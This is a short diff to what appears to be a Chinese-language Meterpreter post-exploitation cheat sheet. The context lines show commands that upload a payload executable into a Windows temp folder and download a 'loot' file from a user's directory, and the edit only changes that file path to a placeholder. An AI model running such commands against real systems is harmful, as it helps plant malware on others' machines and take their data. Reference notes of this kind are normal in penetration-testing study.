@@ -59,7 +59,7 @@ getsystem
 
 ```text
 upload /local/payload.exe C:\Windows\Temp\payload.exe
-download C:\Users\Public\loot.txt /tmp/loot.txt
+download C:\Users\<USER>\loot.txt /tmp/loot.txt
 ```
 
 ### 内存执行
